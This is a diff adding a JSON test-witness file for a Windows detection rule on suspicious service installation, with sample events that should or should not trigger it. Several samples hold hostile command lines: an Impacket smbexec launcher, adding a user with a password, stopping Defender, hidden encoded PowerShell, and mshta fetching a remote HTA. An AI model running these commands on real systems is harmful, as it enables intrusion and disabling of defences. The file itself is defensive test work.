@@ -1,0 +1,485 @@
+{
+ "automaton": {
+  "atoms": 9,
+  "classes": 42,
+  "fields": 4,
+  "states": 275,
+  "tests": 18
+ },
+ "automaton_sha256": "818d6355efc7166128e31152605e38753eb37c4f11d3641118b4a90d773932c7",
+ "digest": "5e0d89262addffb82077ecfa95b9f4d05da223a6a298b4a9534bb82ff5da19a9",
+ "format": 1,
+ "kind": "rule",
+ "rule": "T1569.002_suspicious_service_installation",
+ "rule_file": "detect/detections/T1569.002_suspicious_service_installation/rule.yml",
+ "rule_sha256": "343d79e1efcfba2c786545728ab815339ef57964cdc855c1f3cb122747504e39",
+ "unicode": "15.1.0",
+ "witnesses": [
+  {
+   "event": {
+    "EventID": "7045",
+    "ImagePath": "mshta",
+    "Provider_Name": "service control manager"
+   },
+   "fires": true,
+   "name": "shortest event that fires"
+  },
+  {
+   "event": {
+    "EventID": "7045",
+    "ImagePath": "mshta",
+    "Provider_Name": "service control manage"
+   },
+   "fires": false,
+   "name": "nearest event that stays quiet"
+  },
+  {
+   "event": {
+    "AccountName": "LocalSystem",
+    "EventID": 7045,
+    "ImagePath": "%COMSPEC% /Q /c echo cd ^> \\\\127.0.0.1\\C$\\__output 2^>^&1 > %TEMP%\\execute.bat & %COMSPEC% /Q /c %TEMP%\\execute.bat & del %TEMP%\\execute.bat",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "BTOBTO",
+    "ServiceType": "user mode service",
+    "StartType": "demand start",
+    "_case": "Impacket smbexec"
+   },
+   "fires": true,
+   "name": "true_positive #1"
+  },
+  {
+   "event": {
+    "AccountName": "LocalSystem",
+    "EventID": 7045,
+    "ImagePath": "%SystemRoot%\\PSEXESVC.exe",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "PSEXESVC",
+    "ServiceType": "user mode service",
+    "StartType": "demand start",
+    "_case": "Sysinternals PsExec"
+   },
+   "fires": true,
+   "name": "true_positive #2"
+  },
+  {
+   "event": {
+    "AccountName": "LocalSystem",
+    "EventID": 7045,
+    "ImagePath": "%systemroot%\\aBcDeFgH.exe",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "kHdT",
+    "ServiceType": "user mode service",
+    "StartType": "demand start",
+    "_case": "Impacket psexec random name"
+   },
+   "fires": true,
+   "name": "true_positive #3"
+  },
+  {
+   "event": {
+    "AccountName": "LocalSystem",
+    "EventID": 7045,
+    "ImagePath": "C:\\Users\\Public\\svchelper.exe",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "WinDefendHelper",
+    "ServiceType": "user mode service",
+    "StartType": "auto start",
+    "_case": "service from Public"
+   },
+   "fires": true,
+   "name": "true_positive #4"
+  },
+  {
+   "event": {
+    "AccountName": "LocalSystem",
+    "EventID": 7045,
+    "ImagePath": "%COMSPEC% /C start C:\\PerfLogs\\agent.exe",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "UpdSvc",
+    "ServiceType": "user mode service",
+    "StartType": "demand start",
+    "_case": "%COMSPEC% launcher only"
+   },
+   "fires": true,
+   "name": "true_positive #5"
+  },
+  {
+   "event": {
+    "AccountName": "LocalSystem",
+    "EventID": 7045,
+    "ImagePath": "C:\\Windows\\System32\\cmd.exe /c C:\\PerfLogs\\agent.exe",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "PerfMon2",
+    "ServiceType": "user mode service",
+    "StartType": "demand start",
+    "_case": "full cmd.exe path with /c"
+   },
+   "fires": true,
+   "name": "true_positive #6"
+  },
+  {
+   "event": {
+    "AccountName": "LocalSystem",
+    "EventID": 7045,
+    "ImagePath": "cmd /c sc.exe stop WinDefend",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "StopAV",
+    "ServiceType": "user mode service",
+    "StartType": "demand start",
+    "_case": "service used to run one command (cmd /c)"
+   },
+   "fires": true,
+   "name": "true_positive #7"
+  },
+  {
+   "event": {
+    "AccountName": "LocalSystem",
+    "EventID": 7045,
+    "ImagePath": "cmd.exe /Q /c net user support P@ssw0rd1 /add",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "NetSvc",
+    "ServiceType": "user mode service",
+    "StartType": "demand start",
+    "_case": "quiet cmd.exe /Q /c adding a user"
+   },
+   "fires": true,
+   "name": "true_positive #8"
+  },
+  {
+   "event": {
+    "AccountName": "LocalSystem",
+    "EventID": 7045,
+    "ImagePath": "powershell.exe -nop -w hidden -noni -enc JABzAD0ATgBlAHcALQBPAGIAagBlAGMAdAA=",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "a1b2c3d",
+    "ServiceType": "user mode service",
+    "StartType": "demand start",
+    "_case": "encoded PowerShell service (psexec_psh style)"
+   },
+   "fires": true,
+   "name": "true_positive #9"
+  },
+  {
+   "event": {
+    "AccountName": "LocalSystem",
+    "EventID": 7045,
+    "ImagePath": "\\\\SRV-FS01\\ADMIN$\\a3f9c2e.exe",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "a3f9c2e",
+    "ServiceType": "user mode service",
+    "StartType": "demand start",
+    "_case": "binary on a remote ADMIN$ share"
+   },
+   "fires": true,
+   "name": "true_positive #10"
+  },
+  {
+   "event": {
+    "AccountName": "LocalSystem",
+    "EventID": 7045,
+    "ImagePath": "\\\\127.0.0.1\\C$\\Windows\\perfhost2.exe",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "PerfHost2",
+    "ServiceType": "user mode service",
+    "StartType": "demand start",
+    "_case": "loopback UNC path to C$"
+   },
+   "fires": true,
+   "name": "true_positive #11"
+  },
+  {
+   "event": {
+    "AccountName": "LocalSystem",
+    "EventID": 7045,
+    "ImagePath": "C:\\PerfLogs\\maint.bat",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "Maint",
+    "ServiceType": "user mode service",
+    "StartType": "auto start",
+    "_case": "batch file as the service binary"
+   },
+   "fires": true,
+   "name": "true_positive #12"
+  },
+  {
+   "event": {
+    "AccountName": "LocalSystem",
+    "EventID": 7045,
+    "ImagePath": "%SystemRoot%\\PAExec-4120-WS07.exe",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "PAExec-4120-WS07",
+    "ServiceType": "user mode service",
+    "StartType": "demand start",
+    "_case": "PAExec default service name"
+   },
+   "fires": true,
+   "name": "true_positive #13"
+  },
+  {
+   "event": {
+    "AccountName": "LocalSystem",
+    "EventID": 7045,
+    "ImagePath": "%SystemRoot%\\RemComSvc.exe",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "RemComSvc",
+    "ServiceType": "user mode service",
+    "StartType": "demand start",
+    "_case": "RemCom default service name"
+   },
+   "fires": true,
+   "name": "true_positive #14"
+  },
+  {
+   "event": {
+    "AccountName": "LocalSystem",
+    "EventID": 7045,
+    "ImagePath": "%SystemRoot%\\csexecsvc.exe",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "csexecsvc",
+    "ServiceType": "user mode service",
+    "StartType": "demand start",
+    "_case": "CSExec default service name"
+   },
+   "fires": true,
+   "name": "true_positive #15"
+  },
+  {
+   "event": {
+    "AccountName": "LocalSystem",
+    "EventID": 7045,
+    "ImagePath": "C:\\Users\\lama\\Downloads\\printhelper.exe",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "PrintHelper",
+    "ServiceType": "user mode service",
+    "StartType": "auto start",
+    "_case": "service binary in a user's Downloads folder"
+   },
+   "fires": true,
+   "name": "true_positive #16"
+  },
+  {
+   "event": {
+    "AccountName": "LocalSystem",
+    "Channel": "System",
+    "Computer": "LAB-WS01.lab.local",
+    "EventID": 7045,
+    "ImagePath": "cmd.exe /c echo rasd_1a2b3c4d",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "rasd_1a2b3c4d",
+    "ServiceType": "user mode service",
+    "StartType": "demand start",
+    "_case": "red: service_creation emulation"
+   },
+   "fires": true,
+   "name": "true_positive #17"
+  },
+  {
+   "event": {
+    "AccountName": "LocalSystem",
+    "EventID": 7045,
+    "ImagePath": "cmd.exe",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "PrintAssist",
+    "ServiceType": "user mode service",
+    "StartType": "demand start",
+    "_case": "the command interpreter itself as the service binary (a shape public data showed: Splunk Attack Data and EVTX-ATTACK-SAMPLES)"
+   },
+   "fires": true,
+   "name": "true_positive #18"
+  },
+  {
+   "event": {
+    "AccountName": "LocalSystem",
+    "EventID": 7045,
+    "ImagePath": "\"C:\\Windows\\System32\\cmd.exe\" /Q /c whoami > C:\\Windows\\Temp\\o.txt",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "WinSvcHost",
+    "ServiceType": "user mode service",
+    "StartType": "demand start",
+    "_case": "quoted full path to cmd.exe with /Q /c"
+   },
+   "fires": true,
+   "name": "true_positive #19"
+  },
+  {
+   "event": {
+    "AccountName": "LocalSystem",
+    "EventID": 7045,
+    "ImagePath": "C:\\Temp\\mockService.exe",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "mockService",
+    "ServiceType": "user mode service",
+    "StartType": "auto start",
+    "_case": "service binary in C:\\Temp (public data: Splunk Attack Data windows_service_created_with_suspicious_service_path)"
+   },
+   "fires": true,
+   "name": "true_positive #20"
+  },
+  {
+   "event": {
+    "AccountName": "LocalSystem",
+    "EventID": 7045,
+    "ImagePath": "C:\\ProgramData\\upd\\svc.exe",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "UpdSvc",
+    "ServiceType": "user mode service",
+    "StartType": "demand start",
+    "_case": "service binary under ProgramData"
+   },
+   "fires": true,
+   "name": "true_positive #21"
+  },
+  {
+   "event": {
+    "AccountName": "LocalSystem",
+    "EventID": 7045,
+    "ImagePath": "mshta.exe hxxp://203.0.113.9/a.hta",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "HtaSvc",
+    "ServiceType": "user mode service",
+    "StartType": "demand start",
+    "_case": "mshta as the service binary fetching a remote HTA"
+   },
+   "fires": true,
+   "name": "true_positive #22"
+  },
+  {
+   "event": {
+    "AccountName": "LocalSystem",
+    "EventID": 7045,
+    "ImagePath": "C:\\Windows\\System32\\rundll32.exe C:\\PerfLogs\\s.dll,ServiceMain",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "DllSvc",
+    "ServiceType": "user mode service",
+    "StartType": "demand start",
+    "_case": "rundll32 as the service binary"
+   },
+   "fires": true,
+   "name": "true_positive #23"
+  },
+  {
+   "event": {
+    "AccountName": "LocalSystem",
+    "EventID": 7045,
+    "ImagePath": "C:\\ProgramData\\Microsoft\\Windows Defender\\Definition Updates\\x\\upd.exe",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "MpUpd",
+    "ServiceType": "user mode service",
+    "StartType": "demand start",
+    "_case": "an executable (not a .sys driver) dropped beside Defender definitions still alerts"
+   },
+   "fires": true,
+   "name": "true_positive #24"
+  },
+  {
+   "event": {
+    "AccountName": "",
+    "EventID": 7045,
+    "ImagePath": "System32\\drivers\\vmci.sys",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "vmci",
+    "ServiceType": "kernel mode driver",
+    "StartType": "boot start",
+    "_case": "legit driver"
+   },
+   "fires": false,
+   "name": "true_negative #1"
+  },
+  {
+   "event": {
+    "AccountName": "LocalSystem",
+    "EventID": 7045,
+    "ImagePath": "\"C:\\Program Files\\Zabbix Agent 2\\zabbix_agent2.exe\" -c \"C:\\Program Files\\Zabbix Agent 2\\zabbix_agent2.conf\"",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "Zabbix Agent 2",
+    "ServiceType": "user mode service",
+    "StartType": "auto start",
+    "_case": "legit vendor service"
+   },
+   "fires": false,
+   "name": "true_negative #2"
+  },
+  {
+   "event": {
+    "AccountName": "",
+    "EventID": 7036,
+    "ImagePath": "",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "PSEXESVC",
+    "ServiceType": "",
+    "StartType": "",
+    "_case": "other System event id"
+   },
+   "fires": false,
+   "name": "true_negative #3"
+  },
+  {
+   "event": {
+    "AccountName": "LocalSystem",
+    "EventID": 7045,
+    "ImagePath": "%SystemRoot%\\system32\\svchost.exe -k wusvcs -p",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "WaaSMedicSvc",
+    "ServiceType": "user mode service",
+    "StartType": "demand start",
+    "_case": "Windows Update medic service with System32 binary"
+   },
+   "fires": false,
+   "name": "true_negative #4"
+  },
+  {
+   "event": {
+    "Channel": "Application",
+    "EventID": 7045,
+    "ImagePath": "cmd /c C:\\Program Files\\Vendor\\prejob.cmd",
+    "Provider_Name": "Vendor-Backup-Agent",
+    "ServiceName": "BackupJob",
+    "_case": "event id 7045 from a different provider (IDs are only unique per provider)"
+   },
+   "fires": false,
+   "name": "true_negative #5"
+  },
+  {
+   "event": {
+    "AccountName": "LocalSystem",
+    "EventID": 7045,
+    "ImagePath": "\"C:\\Program Files\\Acme\\cmdagent.exe\" --service",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "AcmeAgent",
+    "ServiceType": "user mode service",
+    "StartType": "auto start",
+    "_case": "look-alike: a vendor binary whose name starts with cmd (cmdagent.exe) is not the command interpreter"
+   },
+   "fires": false,
+   "name": "true_negative #6"
+  },
+  {
+   "event": {
+    "AccountName": "LocalSystem",
+    "EventID": 7045,
+    "ImagePath": "C:\\Program Files\\Temperature Monitor\\sensorsvc.exe",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "SensorSvc",
+    "ServiceType": "user mode service",
+    "StartType": "auto start",
+    "_case": "look-alike: a vendor folder named Temperature is not a Temp folder"
+   },
+   "fires": false,
+   "name": "true_negative #7"
+  },
+  {
+   "event": {
+    "AccountName": "",
+    "EventID": 7045,
+    "ImagePath": "C:\\ProgramData\\Microsoft\\Windows Defender\\Definition Updates\\{89A68A4E-7A2D-4BF6-AB0B-E3458778981C}\\MpKslDrv.sys",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "MpKslDrv",
+    "ServiceType": "kernel mode driver",
+    "StartType": "demand start",
+    "_case": "Defender kernel driver from its Definition Updates folder (public data: OTRF empire_schtasks_creation_execution_elevated_user)"
+   },
+   "fires": false,
+   "name": "true_negative #8"
+  }
+ ]
+}
